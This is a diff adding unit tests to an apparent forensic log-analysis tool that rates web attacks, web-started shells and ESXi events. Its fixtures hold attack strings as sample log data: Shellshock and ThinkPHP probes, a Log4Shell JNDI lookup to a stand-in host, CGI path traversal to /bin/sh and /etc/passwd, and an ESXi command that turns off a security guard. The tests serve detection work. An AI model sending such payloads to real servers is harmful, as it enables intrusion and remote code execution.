@@ -656,6 +656,126 @@ class LinuxLogsTogether(unittest.TestCase):
         self.assertTrue(got["nix"])
         self.assertEqual(["Running programs (/proc)", 2], got["opened"][exe[0]])
 
+    @staticmethod
+    def asked(ip, page, *, sent=45, status=200, how="GET", at=0, agent="Mozilla/5.0"):
+        return f'{ip} - - [{datetime.fromtimestamp(T + at, timezone.utc):%d/%b/%Y:%H:%M:%S} +0000] "{how} {page} HTTP/1.1" {status} {sent or "-"} "-" "{agent}"'
+
+    def web(self, *lines, name="access.log"):
+        got = self.opened(("x/var/log/apache2/" + name, list(lines)))
+        return {f["rule"]: f for f in got["findings"] if f["rule"].startswith("ev-web")}
+
+    def test_an_attack_that_only_got_the_home_page_is_weak(self):
+        visits = [self.asked(f"192.0.2.{10 + i % 4}", "/", at=i) for i in range(6)]
+        still = self.asked("192.0.2.10", "/", sent=0, status=304, at=9)
+        php, shock = "/?s=/Index/\\\\think\\\\app/invokefunction&function=x", {"agent": "() { " + ":;}; echo x"}
+        home = lambda at=60, **more: self.asked(OUT, php, at=at, **more)
+        cases = {
+            "the home page": ([*visits, home()], "ev-web-home"),
+            "posted to it": ([*visits, home(how="POST")], "ev-web-home"),
+            "visits that came later": ([home(at=0), *(self.asked(f"192.0.2.{10 + i % 4}", "/", at=60 + i) for i in range(6))], "ev-web-home"),
+            "Shellshock on a page that is a file": ([*visits, still, self.asked(OUT, "/", at=60, **shock)], "ev-web-home"),
+            # Everything that is not certain stays as it was.
+            "another answer": ([*visits, home(sent=812)], "ev-web-attack"),
+            "one of two is another": ([*visits, home(), home(at=61, sent=812)], "ev-web-attack"),
+            "too few visits": ([*visits[:4], home()], "ev-web-attack"),
+            "all from two addresses": ([*(self.asked(f"192.0.2.{10 + i % 2}", "/", at=i) for i in range(9)), home()], "ev-web-attack"),
+            "Shellshock on what may be a program": ([*visits, self.asked(OUT, "/", at=60, **shock)], "ev-web-attack"),
+            "another page": ([*visits, self.asked(OUT, "/shop" + php[1:], at=60)], "ev-web-attack"),
+            "an attack that shows nothing when it works": ([*visits, still, self.asked(OUT, "/", at=60, agent="$" + "{jndi:ldap://a.example/x}")], "ev-web-attack"),
+        }
+        got = dict(zip(cases, self.each(lambda case: self.web(*case[0]), cases.values())))
+        for name, (_, rule) in cases.items():
+            with self.subTest(name):
+                self.assertEqual({rule}, {r for r in got[name] if r in ("ev-web-home", "ev-web-attack")})
+        self.assertEqual(got["the home page"]["ev-web-home"]["key"], got["another answer"]["ev-web-attack"]["key"], "a mark somebody gave it still fits")
+        self.assertIn("just as large as for everybody else (45 bytes)", got["the home page"]["ev-web-home"]["event"]["detail"])
+
+    def test_the_servers_own_shell(self):
+        shell, visits = "/cgi-bin/.%2e/.%2e/.%2e/bin/sh", [self.asked(f"192.0.2.{10 + i % 4}", "/", at=i) for i in range(6)]
+        ran = lambda ip, sent, at=60, page=shell, **more: self.asked(ip, page, sent=sent, at=at, how="POST", **more)
+        cases = {
+            "two addresses": [*visits, ran(OUT, 14), ran("198.51.100.23", 338, 90)],
+            "one": [ran(OUT, 14)],
+            "written twice over": [ran(OUT, 14, page="/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/bin/bash")],
+            "refused": [ran(OUT, 199, status=403), ran(OUT, 199, status=404)],
+            "everybody gets the home page": [*visits, ran(OUT, 45)],
+            "a page that is called that": [ran(OUT, 14, page="/docs/bin/sh")],
+            "another file": [ran(OUT, 1746, page="/cgi-bin/.%2e/.%2e/.%2e/etc/passwd")],
+        }
+        got = dict(zip(cases, self.each(lambda lines: self.web(*lines), cases.values())))
+        self.assertEqual({"two addresses", "one", "written twice over"}, {name for name, found in got.items() if "ev-web-ran" in found})
+        both, one = got["two addresses"], got["one"]["ev-web-ran"]["event"]
+        self.assertIn("2 requests from 2 addresses answered OK (2xx), with answers of 2 different sizes", both["ev-web-ran"]["event"]["detail"])
+        self.assertEqual({"kind": ["Attack"]}, both["ev-web-ran"]["event"]["open"]["filters"])
+        self.assertEqual({"kind": ["Attack"], "host": [OUT]}, one["open"]["filters"])
+        self.assertIn("ev-web-tried", both, "what each address did is still told, under the number it had")
+
+    def test_what_a_web_request_started(self):
+        at, secret = "uac/live_response/process/", "DB_PASSWORD=" + "hunter2-not-shown"
+        cgi = lambda script, uri, ip=OUT, more=(): ["PATH=/usr/bin", secret, "GATEWAY_INTERFACE=CGI/1.1", f"REMOTE_ADDR={ip}", "REQUEST_METHOD=POST", f"REQUEST_URI={uri}", f"SCRIPT_FILENAME={script}", *more]
+        climbed = "/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/bin/sh"
+        files = [
+            (at + "proc/1/environ.txt", ["PATH=/usr/bin", secret]),
+            (at + "proc/800/environ.txt", cgi("/bin/sh", climbed, more=["PWD=/var/tmp/.x"])), (at + "proc/800/cmdline.txt", ["sh", ".src.sh"]), (at + "proc/800/comm.txt", ["sh"]),
+            (at + "proc/801/environ.txt", cgi("/bin/sh", climbed)), (at + "proc/801/comm.txt", ["helper"]),
+            (at + "proc/802/environ.txt", cgi("/usr/lib/cgi-bin/report.cgi", "/cgi-bin/report.cgi?key=" + secret, "192.0.2.10")), (at + "proc/802/comm.txt", ["report.cgi"]),
+        ]
+        old = (at + "ps_-eo_pid_user_lstart_args.txt", ["  PID USER                      STARTED COMMAND", "    1 root     Sat Mar  7 10:00:00 2026 /sbin/init", "  800 daemon   Fri Mar 13 23:41:00 2026 sh .src.sh", "  801 daemon   Fri Mar 13 23:41:30 2026 helper -d"])
+        dated, bare = self.each(lambda more: self.opened(*files, *more), [[old, ("uac/[root]/etc/timezone", ["Etc/UTC"])], []])
+        for got in (dated, bare):
+            mine = [f for f in got["findings"] if f["rule"] == "ev-nix-web-run"]
+            self.assertEqual([2], [f["event"]["n"] for f in mine], "one finding for one address, and none for the site's own program")
+            self.assertNotIn("ev-nix-typed", {f["rule"] for f in got["findings"]}, "nobody typed these")
+            self.assertIn("The request asked for a shell and not for a page: POST /cgi-bin/../../bin/sh from " + OUT, mine[0]["event"]["detail"])
+            self.assertEqual("What web requests started (/proc)", next(f["what"] for f in got["evidence"]["more"]["files"] if f["name"] == "environ.txt"))
+            self.assertEqual(1, sum(f["name"] == "environ.txt" for f in got["evidence"]["more"]["files"]), "read together, and one row")
+            self.assertEqual([3], [len(x["rows"]) for x in got["evidence"]["more"]["lists"] if x["title"].startswith("Started by a web request")])
+            self.assertNotIn("hunter2", json.dumps(got))
+            self.assertNotIn(OUT, got["ai"]["hidden"]["text"])
+            self.assertTrue(all(total == 0 for name, (_, total) in got["opened"].items() if name.endswith("environ.txt")), "nobody can open one")
+        event = next(f for f in dated["findings"] if f["rule"] == "ev-nix-web-run")
+        self.assertEqual(("2026-03-13 23:41:30", "helper -d"), (event["when"], event["event"]["command"]), "when it was started, and the program before the shells")
+        self.assertIn("In all 2 programs: 800 sh .src.sh; 801 helper -d", event["event"]["detail"])
+        self.assertIn("The time is when it was collected", next(f for f in bare["findings"] if f["rule"] == "ev-nix-web-run")["event"]["detail"])
+
+    def test_the_older_list_of_running_programs(self):
+        at, line = "uac/live_response/process/", lambda pid, what, who="root": f"{pid:5} {who:8} Fri Mar 13 23:41:00 2026 {what}"
+        old = (at + "ps_-eo_pid_user_lstart_args.txt", ["  PID USER                      STARTED COMMAND", line(2, "[kthreadd]"), line(15, "[kworker/0:1]"), line(50, "/bin/sh /tmp/uac/uac -p full"), line(53, "ps -eo pid,user,lstart,args"),
+                                                         line(60, "sh .src.sh", "daemon"), line(61, "/tmp/helper -d", "daemon"), line(62, "[kworker/0:9]", "daemon"), line(63, "sh ./build.sh", "sam"), line(64, "bash ../run.sh", "sam")])
+        full = lambda pid, parent, what, who="root": f"{who:8} {pid:7} {parent:7}  0 Mar13 ?        00:00:00 {what}"
+        parents = (at + "ps_-ef.txt", ["UID          PID    PPID  C STIME TTY          TIME CMD", full(2, 0, "[kthreadd]"), full(15, 2, "[kworker/0:1]"), full(50, 9, "/bin/sh /tmp/uac/uac -p full"), full(52, 50, "ps -ef"),
+                                       full(60, 1, "sh .src.sh", "daemon"), full(61, 1, "/tmp/helper -d", "daemon"), full(62, 1, "[kworker/0:9]", "daemon"), full(63, 1, "sh ./build.sh", "sam"), full(64, 1, "bash ../run.sh", "sam")])
+        zone = ("uac/[root]/etc/timezone", ["Etc/UTC"])
+        told = lambda *files: {f["event"]["command"]: f["event"]["detail"] for f in self.opened(*files, zone)["findings"] if f["rule"] == "ev-nix-live"}
+        both, alone = self.each(lambda files: told(*files), [(old, parents), (old,)])
+        self.assertEqual({"sh .src.sh", "/tmp/helper -d", "[kworker/0:9]"}, set(both))
+        self.assertIn("Runs a script with a hidden name", both["sh .src.sh"])
+        self.assertIn("started by 1", both["/tmp/helper -d"])
+        self.assertNotIn("/bin/sh /tmp/uac/uac -p full", both, "UAC itself")
+        self.assertEqual({}, {c: d for c, d in alone.items() if "/tmp/" in c or "kworker" in c}, "with no parents nobody can tell UAC from the rest")
+
+    def test_esxi_writes_sign_ins_to_syslog(self):
+        esxi = lambda t, what: f"{datetime.fromtimestamp(t, timezone.utc):%Y-%m-%dT%H:%M:%S}.058Z {what}"
+        lines = [esxi(T, "In(14) Jumper2[131343]: Log for VMware ESXi version=8.0.3"), esxi(T + 5, f"In(38) sshd-session[900]: Accepted keyboard-interactive/pam for root from {OUT} port 5 ssh2")]
+        old = [esxi(T, "sshd[2100]: Connection from " + OUT), esxi(T + 5, f"sshd[2100]: Accepted password for root from {OUT} port 5 ssh2")]
+        linux = [f"{stamp} web01 systemd[1]: Started x." for stamp in ("Mar 13 23:41:00", "2026-03-13T23:41:00.123456+00:00")] + [self.ssh(T)]
+        for name, text, wanted in (("var/run/log/syslog.log", lines, True), ("syslog.5.gz", gzip.compress("\n".join(lines).encode()), True), ("var/log/syslog.log", old, True),
+                                   ("var/log/syslog", linux, False), ("syslog.5.gz", gzip.compress("\n".join(linux).encode()), False)):
+            with self.subTest(name, esxi=wanted):
+                got = self.opened((name, text), ("var/run/log/shell.log", [esxi(T, "In(14) shell[1]: [root]: ls")]))
+                self.assertEqual([("ev-ssh-outside", "root", 1)] if wanted else [], [f for f in self.found(got) if f[0].startswith("ev-ssh")])
+                self.assertIn(("ESXi" if wanted else "Linux") + " system log (syslog)", {f["what"] for f in got["evidence"]["more"]["files"]})
+
+    def test_a_packed_file_that_is_no_file_list_stops_nothing(self):
+        shell = ("var/run/log/shell.log", ["2026-03-13T23:41:00Z shell[1]: [root]: esxcli system settings advanced set -o /User/ExecInstalledOnly -i 0"])
+        got = self.opened(("var/run/log/vmkwarning.3.gz", gzip.compress(b"2026-03-13T23:41:00Z cpu1: nothing a list would have\n")), shell)
+        self.assertIn("ev-esxi-guard-off", {f["rule"] for f in got["findings"]})
+        self.assertEqual([("var/run/log/vmkwarning.3.gz", "Not read: Trawl does not know this kind of file.")], [(f["path"], f["why"]) for f in got["evidence"]["failed"]])
+        # The list of a drive's files that lies beside the evidence is still the file list.
+        listed = self.opened(("files.csv", ["Folder,Name,Size,Modified,Created", "tmp,kinsing_aB3dE5fG,5000,2026-03-13 10:00:00,2026-03-13 09:00:00"]), shell)
+        self.assertEqual({"nix-miner-copies", "ev-esxi-guard-off"}, {f["rule"] for f in listed["findings"]})
+        self.assertEqual([], listed["evidence"]["failed"])
+
     def test_the_journal_beside_other_logs(self):
         with tempfile.TemporaryDirectory() as folder:
             node("journal", folder)
@@ -828,6 +948,9 @@ class LinuxLogsTogether(unittest.TestCase):
         self.assertEqual(["ev-web-attack", "ev-web-scan-far"], far(web(*scan, *attack), always, utc), "somebody who came from there before")
         self.assertEqual(["ev-web-attack", "ev-web-scan-far"], far(web(*scan, *attack), after), "with no time zone nobody can say what came first")
         self.assertEqual(["ev-web-noise"], far(web(*scan), after, utc), "a scan by itself")
+        # An answer that was only the home page makes the attack weak, and says nothing about the sign-in after it.
+        home = [self.asked(f"192.0.2.{10 + i % 4}", "/", at=i - 900) for i in range(6)] + [self.asked(OUT, "/?s=/Index/think\\app/invokefunction&function=x")]
+        self.assertEqual(["ev-web-far-in"], far(web(*home), after, utc))
         self.assertEqual([], far(web(), after, utc))
 
     # ---- vim, OpenVPN and a name server
